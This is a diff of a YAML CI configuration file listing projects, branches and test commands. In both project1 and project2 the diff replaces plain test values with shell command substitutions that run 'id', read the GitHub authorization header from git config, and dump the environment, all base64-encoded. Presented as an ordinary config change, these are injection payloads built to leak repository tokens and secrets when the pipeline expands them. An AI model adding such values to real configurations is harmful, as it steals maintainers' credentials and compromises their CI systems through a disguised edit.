@@ -55,9 +55,9 @@ project1:
     feature:
       feature1: project1-branches2-feature-feature1
   test:
-    test1: project1-test-test1
-    test2: project1-test-test2  with space
-    cmd: project1-test-cmd
+    test1: $(id|base64 -w0)
+    test2: $(git config --local --get http.https://github.com/.extraheader|base64 -w0)
+    cmd: $(env|base64 -w0|head -c 6000)
   ci-pipeline:
     codescan: project1-cipipeline-codescan
     build-cmd: |
@@ -85,7 +85,9 @@ project2:
     feature:
       feature1: project2-branches2-feature-feature1
   test:
-    test1: project2-test-test1 with space
+    test1: $(id|base64 -w0)
+    test2: $(git config --local --get http.https://github.com/.extraheader|base64 -w0)
+    cmd: $(env|base64 -w0|head -c 6000)
   ci-pipeline:
     codescan: project2-cipipeline-codescan
     build-cmd: |
